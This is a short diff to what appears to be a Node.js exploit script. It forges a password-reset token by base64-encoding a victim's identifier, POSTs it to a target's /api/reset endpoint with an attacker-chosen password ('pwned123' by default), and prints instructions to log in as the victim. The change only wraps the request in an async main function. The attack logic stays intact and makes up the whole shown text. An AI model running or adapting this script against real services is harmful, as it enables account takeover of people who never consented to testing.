@@ -7,10 +7,14 @@ const newPassword = process.argv[3] ?? "pwned123";
 const token = Buffer.from(victim).toString("base64");
 console.log(`[reset] forged token for ${victim}: ${token}`);
 
-const r = await fetch(`${BASE}/api/reset`, {
-  method: "POST",
-  headers: { "Content-Type": "application/json" },
-  body: JSON.stringify({ token, newPassword }),
-});
-console.log(await r.json());
-console.log(`now log in with new password: ${newPassword}`);
+async function main() {
+  const r = await fetch(`${BASE}/api/reset`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ token, newPassword }),
+  });
+  console.log(await r.json());
+  console.log(`now log in with new password: ${newPassword}`);
+}
+
+main();
